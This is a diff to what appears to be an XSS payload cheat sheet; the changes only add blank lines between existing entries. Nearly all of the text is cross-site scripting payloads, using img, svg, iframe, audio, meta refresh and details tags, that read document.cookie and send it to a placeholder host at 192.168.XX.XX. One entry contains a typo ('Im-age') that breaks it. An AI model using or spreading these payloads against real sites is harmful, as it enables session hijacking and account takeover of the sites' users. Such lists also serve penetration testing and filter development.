@@ -10,14 +10,23 @@ Sometimes the filter treat specific tag differently. e.g. `<img>`
 # Others 
 ```
 0\"autofocus/onfocus=alert(1)--><video/poster/onerror=prompt(2)>"-confirm(3)-"
+
 <img src="valid-image.png" onload="fetch('http://192.168.XX.XX/?c=' + document.cookie)">
+
 'onload='let x = new Image;x.src="http://192.168.XX.XX/?"+document.cookie'
+
 'onerror='var a = new Im-age;a.src="http://192.168.XX.XX/?"+document.cookie'
+
 <svg onload="fetch('http://192.168.XX.XX/?c=' + document.cookie)"></svg>
+
 'onload="fetch('http://192.168.XX.XX/?c=' + document.cookie)"></svg>
+
 <iframe src="javascript:fetch('http://192.168.XX.XX/?c=' + document.cookie)"></iframe>
+
 <meta http-equiv="refresh" content="0; url=http://192.168.XX.XX/?c=' + document.cookie">
+
 <audio src="x" onerror="fetch('http://192.168.XX.XX/?c=' + document.cookie)"></audio>
+
 <details ontoggle="fetch('http://192.168.XX.XX/?c=' + document.cookie)">
   <summary>Click me</summary>
 </details>
